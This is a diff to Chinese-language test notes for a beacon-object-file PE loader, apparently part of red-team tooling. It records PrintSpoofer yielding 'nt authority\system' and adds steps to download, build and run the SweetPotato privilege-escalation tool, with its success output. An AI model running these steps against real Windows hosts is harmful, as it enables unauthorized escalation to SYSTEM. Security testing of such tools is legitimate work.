@@ -152,3 +152,21 @@ python scripts/test_bof.py --bof bin\pe_run.x64.o --pe bin\upstream\PrintSpoofer
   `CreateProcessAsUser` 返回 ERROR_ACCESS_DENIED(5)。带上 `-d <当前会话号>`（`(Get-Process -Id $PID).SessionId`）
   会先 `SetTokenInformation(TokenSessionId)`，随后 `[+] CreateProcessAsUser() OK`。
   实测：`-d 1 -c "cmd.exe /c whoami > w.txt"` → w.txt 内容 `nt authority\system`。
+
+## 9. SweetPotato 源码构建（上游无 release）
+
+CCob/SweetPotato 只有源码（master 分支无 release 资产），目标框架 net461，依赖 NuGet 包
+dnMerge 0.5.13 / NtApiDotNet 1.1.32。本机 .NET SDK 10.0.301 可直接构建（参考程序集目录为空，
+用 FrameworkPathOverride 指到运行时目录）：
+
+```powershell
+curl -L -o sp.zip https://codeload.github.com/CCob/SweetPotato/zip/refs/heads/master
+Expand-Archive sp.zip -DestinationPath sp_src
+# 把 dnMerge.0.5.13 / NtApiDotNet.1.1.32 的 nupkg 解到 SweetPotato-master\packages\<id>.<ver>
+cd SweetPotato-master
+dotnet build SweetPotato.csproj -c Release /p:FrameworkPathOverride='C:\Windows\Microsoft.NET\Framework64\v4.0.30319'
+# → bin\Release\SweetPotato.exe (926208 B, dnMerge 已合并 NtApiDotNet)
+```
+
+实测（host_clr 宿主）：`SweetPotato.x64.exe` 经 CLR 宿主无参运行，走默认 PrintSpoofer 路线 →
+`[+] Server connected to our evil RPC pipe` / `[+] Process created, enjoy!` / `ret=0`。
